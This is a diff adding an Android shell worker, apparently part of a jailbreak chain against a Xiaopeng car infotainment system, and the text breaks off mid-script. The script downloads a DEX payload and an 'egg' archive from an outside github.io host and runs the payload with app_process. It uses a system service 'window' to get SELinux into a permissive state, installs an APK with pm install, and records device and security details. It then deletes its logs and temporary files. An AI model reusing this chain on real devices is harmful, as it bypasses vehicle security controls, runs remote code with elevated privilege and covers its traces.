@@ -1,0 +1,521 @@
+#!/system/bin/sh
+# Item 16 iteration 24: detached production worker for deferred Qwen install.
+
+T=/system/bin/toybox
+BASE="${Q24_BASE:-https://bbingocn.github.io/p}"
+APP="/data/data/com.xp.xpbrowser"
+WORK="$APP/.q24w_$$"
+SDEGG="/sdcard/Download/.q24e_$$.zip"
+BODY_FILE="/sdcard/Download/q24_body.json"
+BODY_TMP="/sdcard/Download/.q24_body_$$.tmp"
+READY_FILE="/sdcard/Download/q24_ready"
+SERVED_FILE="/sdcard/Download/q24_served"
+PROGRESS_FILE="$APP/.q24_progress"
+LOG_FILE="/sdcard/Download/q24_worker.log"
+DEX_OUT_FILE="/sdcard/Download/q24_dex.out"
+POST_FILE="/sdcard/Download/q24_post.json"
+PORT="39087"
+COLLECTOR_WORK="${Q24_LDIR:-}"
+QWEN_APK_URL="${Q24_QWEN_APK_URL:-}"
+QWEN_APK_SHA="${Q24_QWEN_APK_SHA:-41d2815d5d6305041f3029b96320f73102932498be73867c85be536a81075812}"
+QWEN_APK_UA="${Q24_QWEN_APK_UA:-Mozilla/5.0 (Linux; Android 12; G01) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Mobile Safari/537.36}"
+QWEN_PACKAGE="${Q24_QWEN_APK_PACKAGE:-com.aliyun.tongyi}"
+QWEN_ACTIVITY="${Q24_QWEN_APK_ACTIVITY:-com.aliyun.tongyi.SplashActivity}"
+QWEN_VERSION_NAME="${Q24_QWEN_VERSION_NAME:-5.0.6}"
+QWEN_VERSION_CODE="${Q24_QWEN_VERSION_CODE:-50006}"
+EXPECTED_DEX_SHA="${Q24_DEX_SHA:-3a4adfabd5fb8564c3d7e771eaad87fe28e7ad4c564a2d433b08230aeb78b49e}"
+EXPECTED_EGG_SHA="${Q24_EGG_SHA:-98044c5373687171a6c0d7f7ef12377a92d4219823951f91e61f7528c448f040}"
+EGG_ID="${Q24_EGG_ID:-q24_window_egg}"
+AUTO_OPEN_MS="${Q24_AUTO_OPEN_MS:-15000}"
+HOLD_WAIT_SEC="${Q24_HOLD_WAIT_SEC:-45}"
+case "$AUTO_OPEN_MS" in ''|*[!0-9]*) AUTO_OPEN_MS=15000 ;; esac
+case "$HOLD_WAIT_SEC" in ''|*[!0-9]*) HOLD_WAIT_SEC=45 ;; esac
+START_S=$(date +%s 2>/dev/null)
+case "$START_S" in ''|*[!0-9]*) START_S=0 ;; esac
+if [ "$START_S" -gt 0 ]; then
+  COLLECTED_MS="${START_S}000"
+else
+  COLLECTED_MS=0
+fi
+RESULT_PUBLISHED=0
+FAILURE_CODE=""
+FAILURE_DETAIL=""
+
+jstr() {
+  V=$1
+  V=${V//\\/\\\\}
+  V=${V//\"/\\\"}
+  V=${V//$'\r'/ }
+  V=${V//$'\n'/ }
+  V=${V//$'\t'/ }
+  printf '"%s"' "$V"
+}
+
+jnum() {
+  case "$1" in
+    ''|*[!0-9]*) printf 'null' ;;
+    *) printf '%s' "$1" ;;
+  esac
+}
+
+jbool() {
+  if [ "$1" = "true" ] || [ "$1" = "1" ]; then printf 'true'; else printf 'false'; fi
+}
+
+sha_file() {
+  "$T" sha256sum "$1" 2>/dev/null | "$T" cut -d' ' -f1 | "$T" head -n 1 | "$T" tr -d '\r\n'
+}
+
+path_json() {
+  P=$1
+  E=0; R=0; W=0; X=0
+  [ -e "$P" ] && E=1
+  [ -r "$P" ] && R=1
+  [ -w "$P" ] && W=1
+  [ -x "$P" ] && X=1
+  LS=$(ls -ldZ "$P" 2>&1)
+  printf '{"exists":%s,"readable":%s,"writable":%s,"executable":%s,"ls":%s}' \
+    "$(jbool "$E")" "$(jbool "$R")" "$(jbool "$W")" "$(jbool "$X")" "$(jstr "$LS")"
+}
+
+set_progress() {
+  printf '%s\n' "$1" > "$PROGRESS_FILE" 2>/dev/null || true
+}
+
+failure_text() {
+  case "$1" in
+    qwen_apk_url_not_configured|qwen_apk_url_invalid) printf '%s' 'Qwen APK URL 未配置或无效，请在公开 collector 顶部设置 QWEN_APK_URL' ;;
+    apk_download_failed|qwen_apk_download_failed) printf '%s' 'Qwen APK 下载失败（检查 APK URL 或网络）' ;;
+    apk_sha_mismatch|qwen_apk_sha_mismatch|qwen_apk_sha_invalid) printf '%s' 'Qwen APK SHA-256 校验失败' ;;
+    pm_install_failed) printf '%s' 'Qwen 安装失败（pm install -r）' ;;
+    xpaftersalesd_window_or_netmonitor_unavailable) printf '%s' '未进入提权窗口或本地诊断服务不可用' ;;
+    xui_manager_unavailable) printf '%s' 'XuiServiceManager 不可用' ;;
+    operation_unavailable|operation_add_failed) printf '%s' 'OperationService 不可用' ;;
+    qwen_install_not_started|qwen_install_failed) printf '%s' 'Qwen 安装没有产生结果' ;;
+    qwen_execution_timeout) printf '%s' '等待 Qwen 安装结果超时' ;;
+    worker_download_failed|worker_sha_mismatch) printf '%s' '安装 worker 下载或校验失败' ;;
+    dex_download_failed|dex_sha_mismatch) printf '%s' 'DEX 下载或校验失败' ;;
+    egg_download_failed|egg_sha_mismatch) printf '%s' 'egg 下载或校验失败' ;;
+    '') printf '%s' '安装链失败' ;;
+    *) printf '%s' "$1" ;;
+  esac
+}
+
+write_minimal_failure() {
+  if [ -f "$READY_FILE" ]; then
+    return 0
+  fi
+  REASON=$1
+  DETAIL=$2
+  REASON_TEXT=$(failure_text "$REASON")
+  MIN_BODY=$(printf '{"protocol":"xp5-diag-24","iteration":24,"ok":true,"success":false,"failure_reason":%s,"failure_code":%s,"failure_detail":%s,"collected_at_ms":%s,"qwen_launch_at_ms":0,"qwen_auto_open_ms":0,"execution":{},"system":{},"policy":{},"paths":{},"tools":{},"network":{},"delivery":{},"privilege24":{},"qwen":{},"script":{"version":"24-fast-worker","result_port":39087,"cleanup_rc":1}}' \
+    "$(jstr "$REASON_TEXT")" "$(jstr "$REASON")" "$(jstr "$DETAIL")" "$(jnum "$COLLECTED_MS")")
+  printf '%s' "$MIN_BODY" > "$BODY_TMP" 2>/dev/null
+  "$T" mv "$BODY_TMP" "$BODY_FILE" 2>/dev/null
+  echo 1 > "$READY_FILE" 2>/dev/null
+  RESULT_PUBLISHED=1
+  set_progress failed
+}
+
+kill_listener() {
+  if [ -z "$COLLECTOR_WORK" ]; then
+    return 0
+  fi
+  PIDFILE="$COLLECTOR_WORK/listener.pid"
+  [ -f "$PIDFILE" ] || return 0
+  LPID=$("$T" cat "$PIDFILE" 2>/dev/null | "$T" tr -d ' \r\n')
+  case "$LPID" in
+    ''|*[!0-9]*) return 0 ;;
+  esac
+  "$T" pkill -TERM -g "$LPID" 2>/dev/null || true
+  "$T" pkill -TERM -f "nc -s 127.0.0.1 -p $PORT" 2>/dev/null || true
+}
+
+wait_served() {
+  N=0
+  while [ ! -f "$SERVED_FILE" ] && [ "$N" -lt 100 ]; do
+    "$T" sleep 0.1
+    N=$((N + 1))
+  done
+  [ -f "$SERVED_FILE" ]
+}
+
+worker_finish() {
+  RC=$?
+  if [ ! -f "$READY_FILE" ]; then
+    write_minimal_failure "${FAILURE_CODE:-worker_failed_rc=$RC}" "${FAILURE_DETAIL:-worker exited before returning a result}"
+    wait_served >/dev/null 2>&1 || true
+    "$T" sleep 2 2>/dev/null || true
+    kill_listener
+    [ -n "$COLLECTOR_WORK" ] && "$T" rm -rf "$COLLECTOR_WORK" 2>/dev/null || true
+  fi
+  "$T" rm -rf "$WORK" "$SDEGG" 2>/dev/null || true
+  rm -f "$PROGRESS_FILE" "$BODY_TMP" "$BODY_FILE" "$READY_FILE" "$SERVED_FILE" "$POST_FILE" "$LOG_FILE" "$DEX_OUT_FILE" 2>/dev/null || true
+  [ -n "$COLLECTOR_WORK" ] && "$T" rm -rf "$COLLECTOR_WORK" 2>/dev/null || true
+}
+trap worker_finish EXIT
+
+set_progress starting
+
+# Keep the Qwen APK URL configurable in the public collector. Reject an
+# unreplaced placeholder before opening the permissive window.
+case "$QWEN_APK_URL" in
+  *REPLACE_WITH*)
+    FAILURE_CODE="qwen_apk_url_not_configured"
+    FAILURE_DETAIL="QWEN_APK_URL still contains the publication placeholder"
+    write_minimal_failure "$FAILURE_CODE" "$FAILURE_DETAIL"
+    wait_served >/dev/null 2>&1 || true
+    "$T" sleep 2 2>/dev/null || true
+    kill_listener
+    exit 0
+    ;;
+  http://*|https://*) ;;
+  *)
+    FAILURE_CODE="qwen_apk_url_not_configured"
+    FAILURE_DETAIL="QWEN_APK_URL is empty or does not start with http:// or https://"
+    write_minimal_failure "$FAILURE_CODE" "$FAILURE_DETAIL"
+    wait_served >/dev/null 2>&1 || true
+    "$T" sleep 2 2>/dev/null || true
+    kill_listener
+    exit 0
+    ;;
+esac
+
+mkdir -p "$WORK" 2>/dev/null
+APP_TMP_RC=$?
+
+ID_OUT=$(id 2>&1)
+UID_VALUE=$(id -u 2>/dev/null)
+[ -n "$UID_VALUE" ] || UID_VALUE=$("$T" sed -n 's/^Uid:[[:space:]]*\([0-9][0-9]*\).*/\1/p' /proc/$$/status 2>/dev/null | "$T" head -n 1)
+CONTEXT=$(cat /proc/$$/attr/current 2>&1)
+ATTR_EXEC=$(cat /proc/$$/attr/exec 2>&1)
+STATUS=$(cat /proc/$$/status 2>/dev/null)
+SECCOMP=$(printf '%s\n' "$STATUS" | "$T" sed -n 's/^Seccomp:[[:space:]]*//p' | "$T" tr -d ' \r\n')
+NO_NEW_PRIVS=$(printf '%s\n' "$STATUS" | "$T" sed -n 's/^NoNewPrivs:[[:space:]]*//p' | "$T" tr -d ' \r\n')
+CAP_EFF=$(printf '%s\n' "$STATUS" | "$T" sed -n 's/^CapEff:[[:space:]]*//p' | "$T" tr -d ' \r\n')
+ENFORCE_RAW=$(cat /sys/fs/selinux/enforce 2>/dev/null)
+case "$ENFORCE_RAW" in 1) SELINUX_MODE=Enforcing ;; 0) SELINUX_MODE=Permissive ;; *) SELINUX_MODE=unknown ;; esac
+GETENFORCE_OUT=$(getenforce 2>&1)
+
+TOOLS_JSON="{"
+TOOL_SEP=""
+for tool in curl nc toybox sh id getprop pm am app_process runcon su; do
+  tool_path=$(command -v "$tool" 2>/dev/null | "$T" head -n 1)
+  TOOLS_JSON="$TOOLS_JSON$TOOL_SEP\"$tool\":$(jstr "$tool_path")"
+  TOOL_SEP=","
+done
+TOOLS_JSON="$TOOLS_JSON}"
+
+QWEN_BEFORE_RAW=$("$T" timeout 3 /system/bin/pm path "$QWEN_PACKAGE" 2>&1)
+QWEN_BEFORE_RC=$?
+QWEN_BEFORE_PRESENT=0
+case "$QWEN_BEFORE_RAW" in package:*) QWEN_BEFORE_PRESENT=1 ;; esac
+QWEN_BEFORE_PATH=$(printf '%s\n' "$QWEN_BEFORE_RAW" | "$T" grep '^package:' | "$T" head -n 1)
+
+PATHS_JSON=$(printf '{"browser_data":%s,"sdcard_download":%s,"local_tmp":%s,"operation_egg":%s,"log_aftersales":%s,"cache_aftersales":%s,"data_system":%s,"misc_adb":%s}' \
+  "$(path_json "$APP")" "$(path_json /sdcard/Download)" "$(path_json /data/local/tmp)" \
+  "$(path_json /data/operation/resource/egg)" "$(path_json /data/Log/aftersales)" \
+  "$(path_json /cache/aftersales)" "$(path_json /data/system)" "$(path_json /data/misc/adb)")
+
+SYSTEM_JSON=$(printf '{"fingerprint":%s,"release":%s,"sdk":%s,"build_type":%s,"build_tags":%s,"debuggable":%s,"model":%s,"device":%s,"boot_id":%s}' \
+  "$(jstr "$(getprop ro.build.fingerprint)")" "$(jstr "$(getprop ro.build.version.release)")" \
+  "$(jstr "$(getprop ro.build.version.sdk)")" "$(jstr "$(getprop ro.build.type)")" \
+  "$(jstr "$(getprop ro.build.tags)")" "$(jstr "$(getprop ro.debuggable)")" \
+  "$(jstr "$(getprop ro.product.model)")" "$(jstr "$(getprop ro.product.device)")" \
+  "$(jstr "$(cat /proc/sys/kernel/random/boot_id 2>/dev/null)")")
+
+POLICY_JSON=$(printf '{"selinux":%s,"selinux_raw":%s,"getenforce_output":%s,"attr_current":%s,"attr_exec":%s,"xpbrowser_debugable":%s,"repairmode":%s,"build_type":%s,"build_tags":%s,"ro_debuggable":%s,"ro_secure":%s,"ro_adb_secure":%s,"ro_product_userdev":%s}' \
+  "$(jstr "$SELINUX_MODE")" "$(jstr "$ENFORCE_RAW")" "$(jstr "$GETENFORCE_OUT")" \
+  "$(jstr "$CONTEXT")" "$(jstr "$ATTR_EXEC")" "$(jstr "$(getprop sys.xiaopeng.xpbrowser_debugable)")" \
+  "$(jstr "$(getprop persist.sys.xiaopeng.repairmode)")" "$(jstr "$(getprop ro.build.type)")" \
+  "$(jstr "$(getprop ro.build.tags)")" "$(jstr "$(getprop ro.debuggable)")" \
+  "$(jstr "$(getprop ro.secure)")" "$(jstr "$(getprop ro.adb.secure)")" \
+  "$(jstr "$(getprop ro.product.userdev)")")
+
+EXECUTION_JSON=$(printf '{"shell_pid":%s,"uid":%s,"id":%s,"context":%s,"seccomp":%s,"no_new_privs":%s,"cap_eff":%s}' \
+  "$(jnum "$$")" "$(jnum "$UID_VALUE")" "$(jstr "$ID_OUT")" "$(jstr "$CONTEXT")" \
+  "$(jstr "$SECCOMP")" "$(jstr "$NO_NEW_PRIVS")" "$(jstr "$CAP_EFF")")
+
+set_progress assets
+
+DEX_DL_RC=127
+EGG_DL_RC=127
+DEX_SIZE=""
+DEX_SHA=""
+DEX_SHA_MATCH=0
+EGG_SIZE=""
+EGG_SHA=""
+EGG_SHA_MATCH=0
+
+curl -sS --max-time 60 --fail -o "$WORK/d" "$BASE/d24" >/dev/null 2>&1
+DEX_DL_RC=$?
+if [ "$DEX_DL_RC" -eq 0 ]; then
+  DEX_SIZE=$("$T" wc -c < "$WORK/d" 2>/dev/null | "$T" tr -d ' \r\n')
+  DEX_SHA=$(sha_file "$WORK/d")
+  [ -n "$DEX_SHA" ] && [ "$DEX_SHA" = "$EXPECTED_DEX_SHA" ] && DEX_SHA_MATCH=1
+fi
+
+curl -sS --max-time 60 --fail -o "$SDEGG" "$BASE/e24" >/dev/null 2>&1
+EGG_DL_RC=$?
+if [ "$EGG_DL_RC" -eq 0 ]; then
+  EGG_SIZE=$("$T" wc -c < "$SDEGG" 2>/dev/null | "$T" tr -d ' \r\n')
+  EGG_SHA=$(sha_file "$SDEGG")
+  [ -n "$EGG_SHA" ] && [ "$EGG_SHA" = "$EXPECTED_EGG_SHA" ] && EGG_SHA_MATCH=1
+fi
+
+DELIVERY_JSON=$(printf '{"base_url":%s,"dex":{"curl_rc":%s,"size":%s,"sha256":%s,"sha_match":%s,"app_process_rc":null,"app_process_output":""},"egg":{"curl_rc":%s,"size":%s,"sha256":%s,"sha_match":%s}}' \
+  "$(jstr "$BASE")" "$(jnum "$DEX_DL_RC")" "$(jnum "$DEX_SIZE")" "$(jstr "$DEX_SHA")" "$(jbool "$DEX_SHA_MATCH")" \
+  "$(jnum "$EGG_DL_RC")" "$(jnum "$EGG_SIZE")" "$(jstr "$EGG_SHA")" "$(jbool "$EGG_SHA_MATCH")")
+
+DEX_APP_OUT=""
+DEX_APP_RC=127
+if [ "$DEX_DL_RC" -ne 0 ]; then
+  FAILURE_CODE="dex_download_failed"
+elif [ "$DEX_SHA_MATCH" -ne 1 ]; then
+  FAILURE_CODE="dex_sha_mismatch"
+elif [ "$EGG_DL_RC" -ne 0 ]; then
+  FAILURE_CODE="egg_download_failed"
+elif [ "$EGG_SHA_MATCH" -ne 1 ]; then
+  FAILURE_CODE="egg_sha_mismatch"
+fi
+
+if [ -z "$FAILURE_CODE" ]; then
+  set_progress dex_start
+  (
+    "$T" timeout 360 /system/bin/app_process -Djava.class.path="$WORK/d" /system/bin DexProbe24 install \
+      "$SDEGG" "$EGG_ID" "$WORK" "$QWEN_APK_URL" "$QWEN_APK_SHA" "$QWEN_APK_UA" \
+      "$WORK/go" "$WORK/install.txt" "$WORK/launch.txt" "$PROGRESS_FILE" "$HOLD_WAIT_SEC" \
+      > "$WORK/dex.out" 2>&1
+    echo $? > "$WORK/dex.rc"
+  ) &
+  DEX_PID=$!
+  wait "$DEX_PID" 2>/dev/null
+  if [ -f "$WORK/dex.rc" ]; then
+    DEX_APP_RC=$("$T" cat "$WORK/dex.rc" 2>/dev/null | "$T" tr -d ' \r\n')
+  else
+    DEX_APP_RC=124
+    FAILURE_CODE="qwen_execution_timeout"
+  fi
+  DEX_APP_OUT=$("$T" cat "$WORK/dex.out" 2>/dev/null)
+else
+  DEX_APP_OUT="download_failed"
+fi
+
+printf '%s\n' "$DEX_APP_OUT" > "$DEX_OUT_FILE" 2>/dev/null
+
+XUI_MANAGER=""
+XUI_OPERATION=""
+NETMONITOR_ENFORCING=""
+OPERATION_ADD_RESULT=""
+WINDOW_REQUEST_SENT=""
+WINDOW_REQUEST_ID=""
+WINDOW_REQUEST_ERROR=""
+WINDOW_POLL_ATTEMPTS=""
+WINDOW_FIRST_SEEN_MS=""
+WINDOW_RESULT=""
+HOLD_ENFORCE_DURING=""
+HOLD_NETMONITOR_DURING=""
+QWEN_INSTALL_REQUESTED=""
+QWEN_INSTALL_DONE=""
+QWEN_APK_DL_RC=""
+QWEN_APK_SHA_MATCH=""
+QWEN_INSTALL_RC=""
+QWEN_LAUNCH_DEFERRED=""
+QWEN_INSTALL_PROOF=""
+DEX_FAILURE_REASON=""
+
+while IFS= read -r L; do
+  case "$L" in
+    xui_manager=*) XUI_MANAGER=${L#*=} ;;
+    xui_operation=*) XUI_OPERATION=${L#*=} ;;
+    netmonitor_enforcing_before=*) NETMONITOR_ENFORCING=${L#*=} ;;
+    operation_add_result=*) OPERATION_ADD_RESULT=${L#*=} ;;
+    window_request_sent=*) WINDOW_REQUEST_SENT=${L#*=} ;;
+    window_request_id=*) WINDOW_REQUEST_ID=${L#*=} ;;
+    window_request_error=*) WINDOW_REQUEST_ERROR=${L#*=} ;;
+    window_poll_attempts=*) WINDOW_POLL_ATTEMPTS=${L#*=} ;;
+    window_first_seen_ms=*) WINDOW_FIRST_SEEN_MS=${L#*=} ;;
+    window_result=*) WINDOW_RESULT=${L#*=} ;;
+    hold_enforce_during=*) HOLD_ENFORCE_DURING=${L#*=} ;;
+    hold_netmonitor_during=*) HOLD_NETMONITOR_DURING=${L#*=} ;;
+    qwen_install_requested=*) QWEN_INSTALL_REQUESTED=${L#*=} ;;
+    qwen_install_done=*) QWEN_INSTALL_DONE=${L#*=} ;;
+    qwen_apk_dl_rc=*) QWEN_APK_DL_RC=${L#*=} ;;
+    qwen_apk_sha_match=*) QWEN_APK_SHA_MATCH=${L#*=} ;;
+    qwen_install_rc=*) QWEN_INSTALL_RC=${L#*=} ;;
+    qwen_launch_deferred=*) QWEN_LAUNCH_DEFERRED=${L#*=} ;;
+    qwen_install_proof=*) QWEN_INSTALL_PROOF=${L#*=} ;;
+    failure_reason=*) DEX_FAILURE_REASON=${L#*=} ;;
+  esac
+done < "$WORK/dex.out" 2>/dev/null
+
+[ -n "$XUI_MANAGER" ] || XUI_MANAGER="not_run"
+[ -n "$XUI_OPERATION" ] || XUI_OPERATION="not_run"
+[ -n "$NETMONITOR_ENFORCING" ] || NETMONITOR_ENFORCING="not_run"
+
+SUCCESS=0
+if [ "$DEX_APP_RC" = "0" ] && [ "$QWEN_INSTALL_DONE" = "true" ]; then
+  case "$QWEN_INSTALL_PROOF" in *QWEN_INSTALLED*) PROOF_OK=1 ;; *) PROOF_OK=0 ;; esac
+  case "$QWEN_INSTALL_PROOF" in *apk_sha_match=1*) PROOF_SHA=1 ;; *) PROOF_SHA=0 ;; esac
+  case "$QWEN_INSTALL_PROOF" in *install_rc=0*) PROOF_RC=1 ;; *) PROOF_RC=0 ;; esac
+  if [ "$PROOF_OK" -eq 1 ] && [ "$PROOF_SHA" -eq 1 ] && [ "$PROOF_RC" -eq 1 ] \
+      && [ "$OPERATION_ADD_RESULT" = "0" ] && [ "$WINDOW_REQUEST_SENT" = "true" ]; then
+    SUCCESS=1
+  fi
+fi
+
+if [ "$SUCCESS" -ne 1 ] && [ -z "$FAILURE_CODE" ]; then
+  FAILURE_CODE="$DEX_FAILURE_REASON"
+  if [ -z "$FAILURE_CODE" ]; then
+    case "$QWEN_INSTALL_PROOF" in
+      *failure_reason=*) FAILURE_CODE=${QWEN_INSTALL_PROOF##*failure_reason=}; FAILURE_CODE=${FAILURE_CODE%% *} ;;
+    esac
+  fi
+  [ -n "$FAILURE_CODE" ] || FAILURE_CODE="qwen_install_failed"
+fi
+
+QWEN_AFTER_RAW=""
+QWEN_AFTER_RC=127
+QWEN_AFTER_PRESENT=0
+QWEN_AFTER_PATH=""
+QWEN_PKG_LIST=""
+if [ "$SUCCESS" -eq 1 ]; then
+  QWEN_AFTER_RAW=$("$T" timeout 3 /system/bin/pm path "$QWEN_PACKAGE" 2>&1)
+  QWEN_AFTER_RC=$?
+  case "$QWEN_AFTER_RAW" in package:*) QWEN_AFTER_PRESENT=1 ;; esac
+  QWEN_AFTER_PATH=$(printf '%s\n' "$QWEN_AFTER_RAW" | "$T" grep '^package:' | "$T" head -n 1)
+  QWEN_PKG_LIST=$("$T" timeout 3 /system/bin/cmd package list packages --show-versioncode 2>/dev/null | "$T" grep "^package:$QWEN_PACKAGE " | "$T" head -n 1)
+fi
+
+LAUNCH_AT_MS=0
+LAUNCH_S=0
+QWEN_AUTO_OPEN_MS=0
+if [ "$SUCCESS" -eq 1 ]; then
+  NOW_S=$(date +%s 2>/dev/null)
+  case "$NOW_S" in ''|*[!0-9]*) NOW_S=$START_S ;; esac
+  # mksh arithmetic is 32-bit; keep epoch milliseconds as decimal text.
+  AUTO_OPEN_S=$((AUTO_OPEN_MS / 1000))
+  AUTO_OPEN_REM=$((AUTO_OPEN_MS % 1000))
+  LAUNCH_S=$((NOW_S + AUTO_OPEN_S))
+  LAUNCH_AT_MS="${LAUNCH_S}$(printf '%03d' "$AUTO_OPEN_REM")"
+  QWEN_AUTO_OPEN_MS=$AUTO_OPEN_MS
+fi
+
+NETWORK_JSON=$(printf '{"collector_base":%s,"dex_curl_rc":%s,"egg_curl_rc":%s,"qwen_apk_url":%s,"qwen_apk_ua":%s,"qwen_apk_sha_expected":%s,"qwen_apk_dl_rc":%s,"qwen_apk_sha_match":%s}' \
+  "$(jstr "$BASE")" "$(jnum "$DEX_DL_RC")" "$(jnum "$EGG_DL_RC")" "$(jstr "$QWEN_APK_URL")" \
+  "$(jstr "$QWEN_APK_UA")" "$(jstr "$QWEN_APK_SHA")" "$(jnum "$QWEN_APK_DL_RC")" "$(jbool "$QWEN_APK_SHA_MATCH")")
+
+QWEN_JSON=$(printf '{"package":%s,"activity":%s,"installed_before":%s,"installed":%s,"pm_path_before":%s,"pm_path":%s,"version_name":%s,"version_code":%s,"install_rc":%s,"sha_match":%s,"launch_scheduled":%s,"auto_open_ms":%s,"launch_at_ms":%s,"after_pm_path_rc":%s,"pkg_list":%s}' \
+  "$(jstr "$QWEN_PACKAGE")" "$(jstr "$QWEN_ACTIVITY")" \
+  "$(jbool "$QWEN_BEFORE_PRESENT")" "$(jbool "$SUCCESS")" "$(jstr "$QWEN_BEFORE_PATH")" \
+  "$(jstr "$QWEN_AFTER_PATH")" "$(jstr "$QWEN_VERSION_NAME")" "$(jstr "$QWEN_VERSION_CODE")" \
+  "$(jnum "$QWEN_INSTALL_RC")" "$(jbool "$QWEN_APK_SHA_MATCH")" "$(jbool "$SUCCESS")" \
+  "$(jnum "$QWEN_AUTO_OPEN_MS")" "$(jnum "$LAUNCH_AT_MS")" "$(jnum "$QWEN_AFTER_RC")" "$(jstr "$QWEN_PKG_LIST")")
+
+PRIVILEGE_JSON=$(printf '{"iteration":24,"enforcing_netmonitor":%s,"ns_enforcing":%s,"xui_manager":%s,"xui_operation":%s,"operation_add_result":%s,"window_request_sent":%s,"window_request_id":%s,"window_request_error":%s,"window_poll_attempts":%s,"window_first_seen_ms":%s,"window_result":%s,"hold_enforce_during":%s,"hold_netmonitor_during":%s,"ns_hold":%s,"qwen_install_requested":%s,"qwen_install_done":%s,"qwen_apk_dl_rc":%s,"qwen_apk_sha_match":%s,"qwen_install_rc":%s,"qwen_launch_deferred":%s,"qwen_install_proof":%s,"failure_code":%s,"dex_rc":%s,"dex_output":%s}' \
+  "$(jstr "$NETMONITOR_ENFORCING")" "$(jstr "$NETMONITOR_ENFORCING")" "$(jstr "$XUI_MANAGER")" \
+  "$(jstr "$XUI_OPERATION")" \
+  "$(jnum "$OPERATION_ADD_RESULT")" "$(jstr "$WINDOW_REQUEST_SENT")" "$(jnum "$WINDOW_REQUEST_ID")" \
+  "$(jstr "$WINDOW_REQUEST_ERROR")" "$(jstr "$WINDOW_POLL_ATTEMPTS")" "$(jstr "$WINDOW_FIRST_SEEN_MS")" \
+  "$(jstr "$WINDOW_RESULT")" "$(jstr "$HOLD_ENFORCE_DURING")" "$(jstr "$HOLD_NETMONITOR_DURING")" \
+  "$(jstr "$HOLD_NETMONITOR_DURING")" \
+  "$(jstr "$QWEN_INSTALL_REQUESTED")" "$(jstr "$QWEN_INSTALL_DONE")" "$(jnum "$QWEN_APK_DL_RC")" \
+  "$(jstr "$QWEN_APK_SHA_MATCH")" "$(jnum "$QWEN_INSTALL_RC")" "$(jstr "$QWEN_LAUNCH_DEFERRED")" \
+  "$(jstr "$QWEN_INSTALL_PROOF")" "$(jstr "$FAILURE_CODE")" "$(jnum "$DEX_APP_RC")" "$(jstr "$DEX_APP_OUT")")
+
+if [ "$SUCCESS" -eq 1 ]; then
+  FAILURE_REASON=""
+  FAILURE_DETAIL=""
+else
+  FAILURE_REASON=$(failure_text "$FAILURE_CODE")
+  FAILURE_DETAIL="阶段代码：$FAILURE_CODE"
+fi
+
+SCRIPT_JSON=$(printf '{"version":"24-fast-worker","result_port":%s,"listener_lifetime_s":180,"writes_files":true,"uses_temp_files":true,"auto_open_ms":%s,"cleanup_rc":0}' \
+  "$(jnum "$PORT")" "$(jnum "$QWEN_AUTO_OPEN_MS")")
+
+WRITE_TESTS_JSON=$(printf '{"app_tmp_mkdir_rc":%s}' "$(jnum "$APP_TMP_RC")")
+
+BODY=$(printf '{"protocol":"xp5-diag-24","iteration":24,"ok":true,"success":%s,"failure_reason":%s,"failure_code":%s,"failure_detail":%s,"collected_at_ms":%s,"qwen_launch_at_ms":%s,"qwen_auto_open_ms":%s,"execution":%s,"system":%s,"policy":%s,"paths":%s,"tools":%s,"network":%s,"delivery":%s,"privilege24":%s,"qwen":%s,"write_tests":%s,"script":%s}' \
+  "$(jbool "$SUCCESS")" "$(jstr "$FAILURE_REASON")" "$(jstr "$FAILURE_CODE")" "$(jstr "$FAILURE_DETAIL")" \
+  "$(jnum "$COLLECTED_MS")" "$(jnum "$LAUNCH_AT_MS")" "$(jnum "$QWEN_AUTO_OPEN_MS")" "$EXECUTION_JSON" \
+  "$SYSTEM_JSON" "$POLICY_JSON" "$PATHS_JSON" "$TOOLS_JSON" "$NETWORK_JSON" "$DELIVERY_JSON" \
+  "$PRIVILEGE_JSON" "$QWEN_JSON" "$WRITE_TESTS_JSON" "$SCRIPT_JSON")
+
+[ -n "$BODY" ] || BODY=$(printf '{"protocol":"xp5-diag-24","iteration":24,"ok":true,"success":false,"failure_reason":"result_build_failed","failure_code":"result_build_failed","failure_detail":"empty payload","collected_at_ms":%s,"qwen_launch_at_ms":0,"qwen_auto_open_ms":0}' "$(jnum "$COLLECTED_MS")")
+
+printf '%s' "$BODY" > "$BODY_TMP" 2>/dev/null
+"$T" mv "$BODY_TMP" "$BODY_FILE" 2>/dev/null
+echo 1 > "$READY_FILE" 2>/dev/null
+RESULT_PUBLISHED=1
+set_progress result_ready
+
+wait_served >/dev/null 2>&1 || true
+if [ -f "$SERVED_FILE" ]; then
+  "$T" sleep 1 2>/dev/null || true
+fi
+kill_listener
+
+LAUNCH_PROOF=""
+RESTORE_STATE="not_checked"
+CONT_PROOF=""
+if [ "$SUCCESS" -eq 1 ]; then
+  NOW_S=$(date +%s 2>/dev/null)
+  case "$NOW_S" in ''|*[!0-9]*) NOW_S=$START_S ;; esac
+  while [ "$NOW_S" -lt "$LAUNCH_S" ]; do
+    "$T" sleep 0.2
+    NOW_S=$(date +%s 2>/dev/null)
+    case "$NOW_S" in ''|*[!0-9]*) NOW_S=$LAUNCH_S ;; esac
+  done
+  printf '1\n' > "$WORK/go" 2>/dev/null
+  N=0
+  while [ ! -f "$WORK/launch.txt" ] \
+      || ! "$T" grep -q 'LAUNCH_DONE' "$WORK/launch.txt" 2>/dev/null \
+      || ! "$T" grep -q 'cont_rc=' "$WORK/launch.txt" 2>/dev/null; do
+    [ "$N" -ge 250 ] && break
+    "$T" sleep 0.1
+    N=$((N + 1))
+  done
+  LAUNCH_PROOF=$("$T" cat "$WORK/launch.txt" 2>/dev/null)
+  case "$LAUNCH_PROOF" in *cont_rc=*) CONT_PROOF=${LAUNCH_PROOF##*cont_rc=}; CONT_PROOF=${CONT_PROOF%% *} ;; esac
+  N=0
+  while [ "$N" -lt 80 ]; do
+    EOUT=$(getenforce 2>&1)
+    case "$EOUT" in
+      *Permission\ denied*|*Enforcing*) RESTORE_STATE="enforcing_restored"; break ;;
+      Permissive) RESTORE_STATE="permissive" ;;
+      *) RESTORE_STATE="$EOUT" ;;
+    esac
+    "$T" sleep 0.1
+    N=$((N + 1))
+  done
+fi
+
+CLEANUP_OUT=""
+CLEANUP_RC=127
+if [ -f "$WORK/d" ]; then
+  CLEANUP_OUT=$("$T" timeout 10 /system/bin/app_process -Djava.class.path="$WORK/d" /system/bin DexProbe24 cleanup "$EGG_ID" 2>&1)
+  CLEANUP_RC=$?
+fi
+
+FINISH_S=$(date +%s 2>/dev/null)
+case "$FINISH_S" in ''|*[!0-9]*) FINISH_S=$START_S ;; esac
+if [ "$FINISH_S" -gt 0 ]; then
